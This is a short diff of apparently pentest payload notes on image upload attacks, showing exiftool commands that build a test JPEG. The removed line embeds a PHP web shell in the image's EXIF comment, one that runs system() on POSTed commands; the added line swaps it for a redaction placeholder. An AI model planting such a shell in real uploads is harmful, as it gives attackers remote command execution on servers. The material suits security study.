@@ -199,7 +199,7 @@ Create a custom picture and insert exif tag with `exiftool`. A list of multiple 
 ```ps1
 convert -size 110x110 xc:white payload.jpg
 exiftool -Copyright="PayloadsAllTheThings" -Artist="Pentest" -ImageUniqueID="Example" payload.jpg
-exiftool -Comment="<?php echo 'Command:'; if($_POST){system($_POST['cmd']);} __halt_compiler();" img.jpg
+exiftool -Comment="[PHP_EXEC_SNIPPET_REDACTED]
 ```
 
 ### PDF Payloads
